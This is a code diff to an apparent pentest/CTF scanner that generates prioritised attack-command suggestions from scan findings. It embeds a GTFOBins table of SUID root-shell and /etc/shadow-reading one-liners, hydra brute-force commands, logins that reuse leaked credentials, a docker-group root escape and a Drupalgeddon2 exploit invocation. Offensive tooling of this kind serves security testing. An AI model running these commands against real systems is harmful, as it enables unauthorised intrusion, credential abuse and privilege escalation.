@@ -27,6 +27,7 @@ from __future__ import annotations
 import json
 import logging
 import re
+from dataclasses import dataclass
 from datetime import datetime
 from pathlib import Path
 from typing import Any
@@ -404,7 +405,11 @@ _HTML_TEMPLATE = r"""<!DOCTYPE html>
 <h2>Suggested Attack Paths</h2>
 {% if attack_commands %}
 {% for cmd in attack_commands %}
+{% if cmd starts with "# ──" %}
+<h3>{{ cmd | replace("# ──", "") | replace("──", "") | trim }}</h3>
+{% else %}
 <div class="command-block">{{ loop.index }}. {{ cmd }}</div>
+{% endif %}
 {% endfor %}
 {% else %}
 <p style="color:var(--text-secondary)">No suggested attack paths.</p>
@@ -901,6 +906,7 @@ def _build_json(state: ScanState) -> str:
         "detected_techs": techs_data,
         "findings": findings_data,
         "loot": loot,
+        "attack_paths": _generate_attack_paths(state),
     }
 
     return json.dumps(report, indent=2, ensure_ascii=False)
@@ -998,18 +1004,500 @@ def _deduplicated_commands(findings: list[Finding], limit: int = 10) -> list[str
     return commands
 
 
+# ---------------------------------------------------------------------------
+# Finding-driven attack path generation
+# ---------------------------------------------------------------------------
+
+
+# GTFOBins SUID exploitation commands for known dangerous binaries
+_GTFOBINS_SUID: dict[str, str] = {
+    "find": "find . -exec /bin/sh -p \\;",
+    "vim": "vim -c ':py3 import os; os.setuid(0); os.execl(\"/bin/bash\", \"bash\")'",
+    "python": "python -c 'import os; os.setuid(0); os.execl(\"/bin/bash\", \"bash\")'",
+    "python3": "python3 -c 'import os; os.setuid(0); os.execl(\"/bin/bash\", \"bash\")'",
+    "perl": "perl -e 'use POSIX qw(setuid); setuid(0); exec \"/bin/bash\";'",
+    "nmap": "nmap --interactive",
+    "bash": "bash -p",
+    "less": "less /etc/shadow",
+    "more": "more /etc/shadow",
+    "nano": "nano /etc/shadow",
+    "cp": "cp /bin/bash /tmp/rootbash && chmod u+s /tmp/rootbash && /tmp/rootbash -p",
+    "mv": "mv /bin/bash /tmp/rootbash && chmod u+s /tmp/rootbash",
+    "tar": "tar cf /dev/null test --checkpoint=1 --checkpoint-action=exec=/bin/sh",
+    "zip": "zip /tmp/test.zip /tmp/test -T -TT 'sh #'",
+    "gdb": "gdb -nx -ex 'python import os; os.setuid(0)' -ex '!sh' -ex quit",
+    "strace": "strace -o /dev/null sh",
+    "ltrace": "ltrace -o /dev/null sh",
+    "ld.so": "/lib64/ld-linux-x86-64.so.2 /bin/bash -p",
+    "env": "env /bin/bash -p",
+    "make": "make -s --eval='x:\\n\\t/bin/bash -p'",
+    "node": "node -e 'require(\"child_process\").spawn(\"/bin/bash\", [\"-p\"], {stdio: [0,1,2]})'",
+    "php": "php -r \"pcntl_exec(\\\"/bin/bash\\\", [\\\"-p\\\"]);\"",
+    "ruby": "ruby -e 'exec \"/bin/bash -p\"'",
+    "lua": "lua -e 'os.execute(\"/bin/bash -p\")'",
+    "awk": "awk 'BEGIN {system(\"/bin/bash -p\")}'",
+    "tcpdump": "tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z /tmp/suid_shell  # create suid wrapper",
+}
+
+
+@dataclass
+class _AttackPath:
+    """A single attack path suggestion derived from findings."""
+
+    category: str      # "Initial Access", "Execution", "Lateral Movement", "Privilege Escalation"
+    title: str         # Short description
+    command: str       # Specific command to execute
+    confidence: str    # "High", "Medium", "Low"
+    priority: int      # Sort key: 0 = highest (RCE), 3 = lowest (info)
+
+    def to_display(self) -> str:
+        """Format as a display string for reports."""
+        return f"[{self.category}] {self.title}\n    {self.command}"
+
+
+def _categorize_finding_severity(severity: Severity) -> int:
+    """Map finding severity to priority (lower = more urgent)."""
+    return {
+        Severity.CRITICAL: 0,
+        Severity.HIGH: 1,
+        Severity.MEDIUM: 2,
+        Severity.LOW: 3,
+        Severity.INFO: 4,
+    }.get(severity, 4)
+
+
+def _generate_finding_driven_attack_paths(
+    findings: list[Finding],
+    services: dict[int, ServiceInfo],
+    techs: list[Any],
+    target: str,
+    hostname: str,
+) -> list[_AttackPath]:
+    """Generate prioritized, finding-driven attack path suggestions.
+
+    Instead of generic "try hydra" suggestions, this function examines
+    actual findings and generates specific, actionable attack commands
+    grouped by MITRE-like categories.
+
+    Args:
+        findings: All findings from the scan.
+        services: Discovered services keyed by port.
+        techs: Detected technologies.
+        target: Target IP address.
+        hostname: Primary hostname.
+
+    Returns:
+        Prioritized list of :class:`_AttackPath` objects.
+    """
+    paths: list[_AttackPath] = []
+    port_set = set(services.keys())
+
+    # ==================================================================
+    # PRIORITY 0: RCE / Unauthenticated Access (CRITICAL)
+    # ==================================================================
+
+    # --- Dev tool findings → use their suggested_commands ---
+    devtool_findings = [f for f in findings if f.module == "web_devtools"]
+    for f in devtool_findings:
+        confidence = "High" if f.severity in (Severity.CRITICAL, Severity.HIGH) else "Medium"
+        for cmd in f.suggested_commands:
+            if cmd.strip():
+                paths.append(_AttackPath(
+                    category="Initial Access",
+                    title=f.title,
+                    command=cmd,
+                    confidence=confidence,
+                    priority=0,
+                ))
+        # If no suggested commands, generate a generic one
+        if not f.suggested_commands or not any(c.strip() for c in f.suggested_commands):
+            # Try to extract URL from evidence
+            url_match = re.search(r"https?://[^\s|]+", f.evidence)
+            url = url_match.group(0) if url_match else f"http://{target}"
+            paths.append(_AttackPath(
+                category="Initial Access",
+                title=f.title,
+                command=f"curl -s {url}  # Investigate exposed dev tool",
+                confidence="Medium",
+                priority=0,
+            ))
+
+    # --- CVE findings with RCE indicators → suggest exploit ---
+    rce_keywords = ("rce", "remote code exec", "code execution", "command injection",
+                    "arbitrary code", "arbitrary command", "deserialization",
+                    "template injection", "ssti", "prototype pollution")
+    for f in findings:
+        if not f.cve:
+            continue
+        desc_lower = f.description.lower()
+        if any(kw in desc_lower for kw in rce_keywords):
+            paths.append(_AttackPath(
+                category="Execution",
+                title=f"CVE Exploit: {f.cve} — {f.title[:80]}",
+                command=f"searchsploit -x {f.cve}  # {f.description[:60]}",
+                confidence="High" if f.severity in (Severity.CRITICAL, Severity.HIGH) else "Medium",
+                priority=0,
+            ))
+
+    # --- Leaked credentials → direct login attempts ---
+    cred_findings = [f for f in findings if any(
+        kw in f.title.lower() for kw in ("credential", "leaked", "token", "password", "api key", "secret")
+    )]
+    for f in cred_findings:
+        # Try to extract username/password from evidence
+        user_match = re.search(r"user(?:name)?[:\s]+(\S+)", f.evidence, re.IGNORECASE)
+        pass_match = re.search(r"pass(?:word)?[:\s]+(\S+)", f.evidence, re.IGNORECASE)
+        token_match = re.search(r"token[:\s]+(\S+)", f.evidence, re.IGNORECASE)
+
+        if user_match and pass_match:
+            user = user_match.group(1).strip("'\"")
+            passwd = pass_match.group(1).strip("'\"")
+            if 22 in port_set:
+                paths.append(_AttackPath(
+                    category="Initial Access",
+                    title=f"Leaked credentials: {user}",
+                    command=f"ssh {user}@{target}  # Password: {passwd}",
+                    confidence="High",
+                    priority=0,
+                ))
+            # Try HTTP auth if web port found
+            for wp in port_set:
+                if wp in KNOWN_WEB_PORTS:
+                    scheme = "https" if wp in (443, 8443) else "http"
+                    url = f"{scheme}://{hostname}" if wp in (80, 443) else f"{scheme}://{hostname}:{wp}"
+                    paths.append(_AttackPath(
+                        category="Initial Access",
+                        title=f"Leaked credentials: {user}",
+                        command=f"curl -u {user}:{passwd} {url}",
+                        confidence="High",
+                        priority=0,
+                    ))
+                    break
+        elif token_match:
+            token = token_match.group(1).strip("'\"")
+            # Jupyter token
+            for wp in port_set:
+                if wp in (8888, 8889, 9999):
+                    paths.append(_AttackPath(
+                        category="Initial Access",
+                        title=f"Jupyter token found",
+                        command=f"curl -s http://{target}:{wp}/api/contents?token={token}",
+                        confidence="High",
+                        priority=0,
+                    ))
+
+    # ==================================================================
+    # PRIORITY 1: Auth Bypass / Credential Exposure (HIGH)
+    # ==================================================================
+
+    # --- SSH with password auth → hydra ---
+    ssh_services = [s for s in services.values() if "ssh" in s.service.lower()]
+    if ssh_services:
+        ssh_tech = next((t for t in techs if "openssh" in t.name.lower() or "ssh" in t.name.lower()), None)
+        ssh_ver = f" {ssh_tech.version}" if ssh_tech and ssh_tech.version else ""
+        paths.append(_AttackPath(
+            category="Initial Access",
+            title=f"SSH{ssh_ver} — brute-force credentials",
+            command=f"hydra -l root -P /usr/share/wordlists/rockyou.txt ssh://{target}",
+            confidence="Medium",
+            priority=1,
+        ))
+        # If we have usernames from findings, use them
+        user_findings = [f for f in findings if "user" in f.title.lower() and "enum" in f.title.lower()]
+        if user_findings:
+            paths.append(_AttackPath(
+                category="Initial Access",
+                title="SSH — targeted brute-force with found usernames",
+                command=f"hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ssh://{target}",
+                confidence="Medium",
+                priority=1,
+            ))
+
+    # --- Internal services → SSH tunneling ---
+    internal_findings = [f for f in findings if "internal" in f.title.lower() or "127.0.0.1" in f.evidence]
+    for f in internal_findings:
+        # Extract port from evidence
+        port_match = re.search(r"127\.0\.0\.1:(\d+)", f.evidence)
+        if port_match:
+            rport = port_match.group(1)
+            # Choose a local port
+            lport = int(rport) + 30000
+            paths.append(_AttackPath(
+                category="Lateral Movement",
+                title=f"Tunnel to internal service on port {rport}",
+                command=f"ssh -L {lport}:127.0.0.1:{rport} user@{target}",
+                confidence="Medium",
+                priority=1,
+            ))
+
+    # --- Vhost findings → probe and brute-force ---
+    vhost_auth_findings = [f for f in findings if "vhost auth" in f.title.lower()]
+    for vf in vhost_auth_findings[:3]:
+        _vh_match = re.search(r"Vhost auth required:\s*([^\s(]+)", vf.title)
+        if _vh_match:
+            _vhost = _vh_match.group(1).strip()
+            paths.append(_AttackPath(
+                category="Initial Access",
+                title=f"Auth-protected vhost: {_vhost}",
+                command=f"hydra -L users.txt -P /usr/share/wordlists/rockyou.txt http://{_vhost} http-get",
+                confidence="Medium",
+                priority=1,
+            ))
+
+    # --- Database services → direct access ---
+    db_ports = {3306: "mysql", 5432: "psql", 1433: "mssql", 6379: "redis-cli", 27017: "mongosh"}
+    for dp, tool in db_ports.items():
+        if dp in port_set:
+            if tool == "mysql":
+                paths.append(_AttackPath(
+                    category="Initial Access",
+                    title="MySQL — try default/weak credentials",
+                    command=f"mysql -h {target} -u root -p  # Try: root:(none), root:root",
+                    confidence="Medium",
+                    priority=1,
+                ))
+            elif tool == "psql":
+                paths.append(_AttackPath(
+                    category="Initial Access",
+                    title="PostgreSQL — try default credentials",
+                    command=f"psql -h {target} -U postgres  # Try: postgres:postgres",
+                    confidence="Medium",
+                    priority=1,
+                ))
+            elif tool == "mssql":
+                paths.append(_AttackPath(
+                    category="Initial Access",
+                    title="MSSQL — try Impacket login",
+                    command=f"impacket-mssqlclient admin@{target}",
+                    confidence="Medium",
+                    priority=1,
+                ))
+            elif tool == "redis-cli":
+                paths.append(_AttackPath(
+                    category="Initial Access",
+                    title="Redis — unauthenticated access check",
+                    command=f"redis-cli -h {target} INFO  # Check for unauth access",
+                    confidence="Medium",
+                    priority=1,
+                ))
+            elif tool == "mongosh":
+                paths.append(_AttackPath(
+                    category="Initial Access",
+                    title="MongoDB — unauthenticated access check",
+                    command=f"mongosh mongodb://{target}  # Check for unauth access",
+                    confidence="Medium",
+                    priority=1,
+                ))
+
+    # ==================================================================
+    # PRIORITY 2: Lateral Movement (MEDIUM)
+    # ==================================================================
+
+    # --- SMB ---
+    if port_set.intersection({139, 445}):
+        paths.append(_AttackPath(
+            category="Lateral Movement",
+            title="SMB — enumerate shares and users",
+            command=f"smbclient -L //{target}/ -N && smbmap -H {target}",
+            confidence="Medium",
+            priority=2,
+        ))
+
+    # --- NFS ---
+    if 2049 in port_set:
+        paths.append(_AttackPath(
+            category="Lateral Movement",
+            title="NFS — mount and inspect shares",
+            command=f"showmount -e {target} && mount -t nfs {target}:/ /mnt/nfs",
+            confidence="Medium",
+            priority=2,
+        ))
+
+    # --- FTP ---
+    if 21 in port_set:
+        paths.append(_AttackPath(
+            category="Initial Access",
+            title="FTP — anonymous login + brute-force",
+            command=f"ftp {target}  # Try anonymous:anonymous, then hydra",
+            confidence="Medium",
+            priority=2,
+        ))
+
+    # --- Kerberos ---
+    if 88 in port_set:
+        paths.append(_AttackPath(
+            category="Lateral Movement",
+            title="Kerberos — user enumeration",
+            command="kerbrute userenum --domain corp.local --dc {target} /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt",
+            confidence="Low",
+            priority=2,
+        ))
+
+    # --- LDAP ---
+    if port_set.intersection({389, 636}):
+        paths.append(_AttackPath(
+            category="Lateral Movement",
+            title="LDAP — enumerate directory",
+            command=f"ldapsearch -x -H ldap://{target} -b '' -s base namingContexts",
+            confidence="Low",
+            priority=2,
+        ))
+
+    # ==================================================================
+    # PRIORITY 3: Privilege Escalation
+    # ==================================================================
+
+    # --- SUID binary findings → GTFOBins exploitation ---
+    suid_findings = [f for f in findings if "suid" in f.title.lower()]
+    for f in suid_findings:
+        for binary, gtfobin_cmd in _GTFOBINS_SUID.items():
+            if binary in f.evidence.lower() or binary in f.title.lower():
+                paths.append(_AttackPath(
+                    category="Privilege Escalation",
+                    title=f"SUID {binary} — GTFOBins exploitation",
+                    command=gtfobin_cmd,
+                    confidence="High",
+                    priority=3,
+                ))
+
+    # --- Docker group membership ---
+    docker_findings = [f for f in findings if "docker" in f.title.lower() and "group" in f.title.lower()]
+    for f in docker_findings:
+        paths.append(_AttackPath(
+            category="Privilege Escalation",
+            title="Docker group — root via container",
+            command="docker run -v /:/host -it alpine chroot /host /bin/bash",
+            confidence="High",
+            priority=3,
+        ))
+
+    # --- Cron job findings ---
+    cron_findings = [f for f in findings if "cron" in f.title.lower()]
+    for f in cron_findings:
+        paths.append(_AttackPath(
+            category="Privilege Escalation",
+            title="Cron jobs — check for writable scripts",
+            command="cat /etc/crontab && ls -la /etc/cron.*  # Look for writable scripts",
+            confidence="Low",
+            priority=3,
+        ))
+
+    # --- Writable sensitive directories ---
+    writable_findings = [f for f in findings if "writable" in f.title.lower()]
+    for f in writable_findings:
+        paths.append(_AttackPath(
+            category="Privilege Escalation",
+            title=f.title,
+            command=f.evidence[:200] if f.evidence else "Check writable directories for privilege escalation",
+            confidence="Medium",
+            priority=3,
+        ))
+
+    # --- CVE findings → searchsploit lookup ---
+    cve_findings = [f for f in findings if f.cve and f.module != "web_devtools"]
+    for f in cve_findings[:5]:  # Limit to top 5 CVEs
+        # Skip if already handled as RCE above
+        desc_lower = f.description.lower()
+        if any(kw in desc_lower for kw in rce_keywords):
+            continue
+        paths.append(_AttackPath(
+            category="Execution",
+            title=f"CVE: {f.cve} — {f.title[:80]}",
+            command=f"searchsploit {f.cve}  # {f.description[:60]}",
+            confidence="High" if f.severity in (Severity.CRITICAL, Severity.HIGH) else "Medium",
+            priority=3,
+        ))
+
+    # ==================================================================
+    # PRIORITY 4: Info Gathering (LOW)
+    # ==================================================================
+
+    # --- Web enumeration ---
+    web_ports_found = []
+    for p in port_set:
+        if p in KNOWN_WEB_PORTS:
+            web_ports_found.append(p)
+        elif p in services and "http" in services[p].service.lower():
+            web_ports_found.append(p)
+    for wp in web_ports_found[:1]:
+        scheme = "https" if wp in (443, 8443, 4443) else "http"
+        if (scheme == "http" and wp == 80) or (scheme == "https" and wp == 443):
+            url = f"{scheme}://{hostname}"
+        else:
+            url = f"{scheme}://{hostname}:{wp}"
+        paths.append(_AttackPath(
+            category="Initial Access",
+            title="Web — directory fuzzing",
+            command=f"feroxbuster -u {url} -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt",
+            confidence="Low",
+            priority=4,
+        ))
+
+    # --- Vulnerable tech → searchsploit ---
+    vulnerable_techs_data = [t for t in techs if t.is_vulnerable]
+    for vtech in vulnerable_techs_data:
+        paths.append(_AttackPath(
+            category="Initial Access",
+            title=f"Vulnerable: {vtech.name} {vtech.version}",
+            command=f"searchsploit {vtech.name} {vtech.version}",
+            confidence="Medium",
+            priority=4,
+        ))
+
+    # --- Tech-specific attacks ---
+    for wp in web_ports_found:
+        scheme = "https" if wp in (443, 8443, 4443) else "http"
+        if (scheme == "http" and wp == 80) or (scheme == "https" and wp == 443):
+            url = f"{scheme}://{hostname}"
+        else:
+            url = f"{scheme}://{hostname}:{wp}"
+
+        port_techs = [t for t in techs if t.port == wp]
+
+        if any(t.name.lower() == "wordpress" for t in port_techs):
+            paths.append(_AttackPath(
+                category="Initial Access",
+                title="WordPress — comprehensive scan",
+                command=f"wpscan --url {url} --enumerate u,p,t --passwords /usr/share/wordlists/rockyou.txt",
+                confidence="Medium",
+                priority=4,
+            ))
+
+        if any(t.name.lower() == "drupal" for t in port_techs):
+            paths.append(_AttackPath(
+                category="Execution",
+                title="Drupal — Drupalgeddon2 RCE",
+                command=f"python3 drupa7-CVE-2018-7600.py {url}",
+                confidence="Medium",
+                priority=4,
+            ))
+
+        if any("spring" in t.name.lower() for t in port_techs):
+            paths.append(_AttackPath(
+                category="Initial Access",
+                title="Spring Boot — actuator env leak",
+                command=f"curl {url}/actuator/env  # Spring Boot actuator",
+                confidence="Medium",
+                priority=4,
+            ))
+
+        break  # One set of tech-specific commands is enough
+
+    # Sort by priority, then by confidence
+    confidence_order = {"High": 0, "Medium": 1, "Low": 2}
+    paths.sort(key=lambda p: (p.priority, confidence_order.get(p.confidence, 3)))
+
+    return paths
+
+
 def _generate_attack_paths(state: ScanState) -> list[str]:
     """Generate context-aware attack path suggestions based on the scan state.
 
-    This uses the detected services, tech stack, vhost findings, and box
-    profile to suggest concrete attack commands that a pentester/CTF player
-    can copy-paste.  Attack paths are prioritized by:
+    Uses the new finding-driven approach that groups suggestions by
+    MITRE-like categories (Initial Access, Execution, Lateral Movement,
+    Privilege Escalation) and generates specific commands for each finding.
 
-    1. Vulnerable technologies (highest priority — known CVEs)
-    2. Vhost authentication findings (401 = potential admin panels)
-    3. Service-specific attacks (SSH, SMB, FTP, etc.)
-    4. Tech-specific web attacks (CMS, framework, server)
-    5. General enumeration commands
+    Falls back to the legacy service-based approach if no findings exist.
 
     Parameters
     ----------
@@ -1019,212 +1507,49 @@ def _generate_attack_paths(state: ScanState) -> list[str]:
     Returns
     -------
     list[str]
-        Ordered list of attack command suggestions.
+        Ordered list of attack command suggestions, formatted with
+        category labels and confidence indicators.
     """
-    commands: list[str] = []
     target = state.target
     hostname = state.primary_hostname or target
-    port_set = set(state.open_ports)
-    services = state.services
-    techs = state.detected_techs
 
-    # --- Vulnerable techs (highest priority) ---
-    vulnerable = state.vulnerable_techs()
-    for vtech in vulnerable:
-        cves = ", ".join(vtech.cves)
-        commands.append(
-            f"# [!] {vtech.name} {vtech.version} is VULNERABLE ({cves}) — "
-            f"searchsploit {vtech.name} {vtech.version}"
+    # Use finding-driven approach if we have findings
+    if state.all_findings:
+        paths = _generate_finding_driven_attack_paths(
+            findings=state.all_findings,
+            services=state.services,
+            techs=state.detected_techs,
+            target=target,
+            hostname=hostname,
         )
+        if paths:
+            # Format paths as display strings
+            commands: list[str] = []
+            current_category = ""
+            for path in paths[:25]:
+                if path.category != current_category:
+                    current_category = path.category
+                    commands.append(f"# ── {current_category} ──")
+                conf_tag = f"[{path.confidence}]" if path.confidence != "Medium" else ""
+                commands.append(
+                    f"{conf_tag} {path.command}  # {path.title}"
+                    if conf_tag else
+                    f"{path.command}  # {path.title}"
+                )
+            return commands
 
-    # --- Vhost findings (high CTF value — often lead to foothold) ---
-    vhost_findings = [f for f in state.all_findings if "Vhost" in f.title and "auth" not in f.title.lower()]
-    vhost_auth_findings = [f for f in state.all_findings if "vhost auth" in f.title.lower()]
-    if vhost_findings or vhost_auth_findings:
-        commands.append("# --- Virtual Hosts (high-value CTF targets) ---")
-        for vf in vhost_findings[:5]:
-            # Extract vhost name
-            _vh_match = re.search(r"Vhost found:\s*([^\s]+)", vf.title)
-            if _vh_match:
-                _vhost = _vh_match.group(1).split(":")[0]
-                commands.append(f"curl -s http://{_vhost}  # Probe vhost content")
-        for vf in vhost_auth_findings[:3]:
-            # Extract vhost name from auth findings
-            _vh_match = re.search(r"Vhost auth required:\s*([^\s(]+)", vf.title)
-            if _vh_match:
-                _vhost = _vh_match.group(1).strip()
-                commands.append(f"# [!] {_vhost} requires auth — try credential brute-forcing")
-                commands.append(f"hydra -L users.txt -P /usr/share/wordlists/rockyou.txt http://{_vhost} http-get")
+    # Fallback: legacy service-based approach (minimal)
+    commands = []
+    port_set = set(state.open_ports)
 
-    # --- SSH ---
-    if 22 in port_set or any("ssh" in s.service.lower() for s in services.values()):
-        # Check if we know the SSH version from tech detection
-        ssh_tech = next((t for t in techs if "openssh" in t.name.lower() or "ssh" in t.name.lower()), None)
-        if ssh_tech and ssh_tech.version:
-            commands.append(f"# SSH: {ssh_tech.name} {ssh_tech.version} on port 22")
-            commands.append(f"searchsploit {ssh_tech.name} {ssh_tech.version}")
-        commands.append(f"ssh {hostname}  # Try default creds: root:root, admin:admin")
+    if 22 in port_set:
         commands.append(f"hydra -l root -P /usr/share/wordlists/rockyou.txt ssh://{target}")
-
-    # --- Web ---
-    web_ports = []
-    for p in state.open_ports:
-        if p in KNOWN_WEB_PORTS:
-            web_ports.append(p)
-        elif p in services and "http" in services[p].service.lower():
-            web_ports.append(p)
-    for wp in web_ports:
-        scheme = "https" if wp in (443, 8443, 4443) else "http"
-        # Omit default ports from URLs for cleaner commands
-        if (scheme == "http" and wp == 80) or (scheme == "https" and wp == 443):
-            url = f"{scheme}://{hostname}"
-        else:
-            url = f"{scheme}://{hostname}:{wp}"
-        commands.append(f"nmap -p{wp} --script http-enum,http-headers,http-methods,http-vuln* {target}")
-        commands.append(f"nikto -h {url}")
-        commands.append(f"feroxbuster -u {url} -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt")
-        commands.append(f"curl -sI {url}  # Check headers for tech stack")
-        break  # One set of web commands is enough; adjust port manually
-
-    # --- SMB ---
     if port_set.intersection({139, 445}):
         commands.append(f"smbclient -L //{target}/ -N")
-        commands.append(f"smbmap -H {target}")
-        commands.append(f"enum4linux -a {target}")
-        commands.append(f"crackmapexec smb {target}")
-
-    # --- FTP ---
     if 21 in port_set:
         commands.append(f"ftp {target}  # Try anonymous:anonymous")
-        commands.append(f"hydra -l admin -P /usr/share/wordlists/rockyou.txt ftp://{target}")
 
-    # --- DNS ---
-    if 53 in port_set:
-        commands.append(f"dnsrecon -d {target} -t std")
-        commands.append(f"dig axfr {target} @{target}")
-
-    # --- SNMP ---
-    if 161 in set(state.udp_ports):
-        commands.append(f"snmpwalk -v2c -c public {target}")
-        commands.append(f"onesixtyone -c /usr/share/seclists/Discovery/SNMP/common-snmp-community-strings.txt {target}")
-
-    # --- LDAP ---
-    if port_set.intersection({389, 636}):
-        commands.append(f"ldapsearch -x -H ldap://{target} -b '' -s base namingContexts")
-        commands.append(f"enum4linux -a {target}")
-
-    # --- Kerberos ---
-    if 88 in port_set:
-        commands.append(f"kerbrute userenum --domain corp.local --dc {target} /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt")
-
-    # --- NFS ---
-    if 2049 in port_set:
-        commands.append(f"showmount -e {target}")
-        commands.append(f"mount -t nfs {target}:/ /mnt/nfs")
-
-    # --- RDP ---
-    if 3389 in port_set:
-        commands.append(f"xfreerdp /v:{target} /cert:ignore /u:admin")
-
-    # --- Database ---
-    db_ports = {3306: "mysql", 5432: "psql", 1433: "mssql", 6379: "redis-cli", 27017: "mongosh"}
-    for dp, tool in db_ports.items():
-        if dp in port_set:
-            if tool == "mysql":
-                commands.append(f"mysql -h {target} -u root -p")
-            elif tool == "psql":
-                commands.append(f"psql -h {target} -U postgres")
-            elif tool == "mssql":
-                commands.append(f"impacket-mssqlclient admin@{target}")
-            elif tool == "redis-cli":
-                commands.append(f"redis-cli -h {target} INFO")
-            elif tool == "mongosh":
-                commands.append(f"mongosh mongodb://{target}")
-
-    # --- Tech-specific attack paths ---
-    for wp in web_ports:
-        scheme = "https" if wp in (443, 8443, 4443) else "http"
-        # Omit default ports from URLs for cleaner commands
-        if (scheme == "http" and wp == 80) or (scheme == "https" and wp == 443):
-            url = f"{scheme}://{hostname}"
-        else:
-            url = f"{scheme}://{hostname}:{wp}"
-
-        port_techs = [t for t in techs if t.port == wp]
-
-        # Detect server tech (Nginx, Apache, etc.) for targeted commands
-        server_techs = [t for t in port_techs if t.category == "server"]
-        for st in server_techs:
-            if st.version:
-                commands.append(f"searchsploit {st.name} {st.version}")
-
-        # WordPress
-        if any(t.name.lower() == "wordpress" for t in port_techs):
-            commands.append(f"wpscan --url {url} --enumerate u,p,t --passwords /usr/share/wordlists/rockyou.txt")
-
-        # Drupal
-        if any(t.name.lower() == "drupal" for t in port_techs):
-            commands.append(f"droopescan scan drupal -u {url}")
-            commands.append(f"python3 drupa7-CVE-2018-7600.py {url}  # Drupalgeddon2")
-
-        # Joomla
-        if any(t.name.lower() == "joomla" for t in port_techs):
-            commands.append(f"joomscan -u {url}")
-
-        # Next.js
-        if any(t.name.lower() == "next.js" for t in port_techs):
-            commands.append(f"curl {url}/_next/data/  # Next.js data endpoint")
-            commands.append(f"curl {url}/api/  # Next.js API routes")
-
-        # ASP.NET
-        if any("asp.net" in t.name.lower() for t in port_techs):
-            commands.append(f"dotnet {url}  # Check for ViewState deserialization")
-
-        # PHP
-        if any(t.name.lower() == "php" for t in port_techs):
-            commands.append(f"feroxbuster -u {url} -x php,txt,bak -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt")
-
-        # Tomcat
-        if any("tomcat" in t.name.lower() for t in port_techs):
-            commands.append(f"hydra -L users.txt -P pass.txt {url} http-get /manager/html")
-
-        # Spring Boot
-        if any("spring" in t.name.lower() for t in port_techs):
-            commands.append(f"curl {url}/actuator/env  # Spring Boot actuator")
-
-        # Nginx
-        if any(t.name.lower() == "nginx" for t in port_techs):
-            nginx_t = next((t for t in port_techs if t.name.lower() == "nginx"), None)
-            if nginx_t and nginx_t.version:
-                commands.append(f"# Nginx {nginx_t.version} — check for path traversal, misconfigurations")
-
-        # Apache
-        if any(t.name.lower() in ("apache", "apache httpd", "apache http server") for t in port_techs):
-            apache_t = next((t for t in port_techs if "apache" in t.name.lower()), None)
-            if apache_t and apache_t.version:
-                commands.append(f"# Apache {apache_t.version} — check for path traversal (CVE-2021-41773, CVE-2021-42013)")
-
-        break  # One set of tech-specific commands per web port group
-
-    # --- Nuclei ---
-    commands.append(f"nuclei -u {target} -t /usr/share/nuclei-templates/")
-
-    # Deduplicate while preserving order — use normalized comparison
-    # to catch near-duplicates like "searchsploit Nginx" vs "searchsploit nginx"
-    seen_normalized: set[str] = set()
-    unique: list[str] = []
-    for cmd in commands:
-        # Normalize: lowercase, collapse whitespace, strip comments for comparison
-        norm = cmd.lower().strip()
-        # Remove inline comments for dedup comparison
-        norm = re.sub(r"\s*#.*$", "", norm).strip()
-        # Collapse multiple spaces
-        norm = re.sub(r"\s+", " ", norm)
-        if norm not in seen_normalized:
-            seen_normalized.add(norm)
-            unique.append(cmd)
-
-    return unique[:25]  # cap at 25 suggestions
+    return commands
 
 
 def _collect_output_files(state: ScanState) -> list[str]:
